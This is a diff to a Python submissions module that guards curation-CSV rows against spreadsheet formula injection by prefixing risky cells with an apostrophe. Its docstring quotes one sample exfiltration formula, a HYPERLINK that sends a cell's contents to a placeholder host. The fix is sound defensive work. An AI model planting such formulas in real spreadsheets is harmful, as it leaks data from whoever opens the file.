@@ -131,6 +131,29 @@ def set_status(submission_id: int, status: str) -> dict | None:
     return _row_to_dict(row) if row else None
 
 
+# Leading characters that make a spreadsheet treat a cell as a formula rather than text.
+# '-' and '+' are included because Excel/Calc accept them as formula starters too.
+_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _csv_safe(value: str) -> str:
+    """Neutralise spreadsheet formula injection in a submitter-supplied cell.
+
+    Everything in this row came from an unauthenticated `POST /api/v1/submissions`, and
+    the first thing that happens to the file afterwards is a human opening it in
+    LibreOffice to curate it. `csv.writer` quotes correctly for CSV, but quoting is not
+    escaping as far as a spreadsheet is concerned: a cell of
+    `=HYPERLINK("http://x/"&A1,"click")` is still a live formula when the file is opened,
+    and the formula language reaches the network and the local filesystem.
+
+    Prefixing with an apostrophe is the standard neutralisation — the cell renders as the
+    literal text and is never evaluated.
+    """
+    if value and value.startswith(_FORMULA_PREFIXES):
+        return "'" + value
+    return value
+
+
 def _append_to_curation(fields: dict) -> None:
     """Append one row to the curation CSV, matching its 26-column header exactly.
 
@@ -140,7 +163,7 @@ def _append_to_curation(fields: dict) -> None:
     """
     path = Path(SUBMISSIONS_CURATION_CSV)
     write_header = not path.exists() or path.stat().st_size == 0
-    row = [str(fields.get(col, "") or "").strip() for col in CURATION_COLUMNS]
+    row = [_csv_safe(str(fields.get(col, "") or "").strip()) for col in CURATION_COLUMNS]
     with open(path, "a", newline="", encoding="utf-8") as f:
         writer = csv.writer(f)
         if write_header:
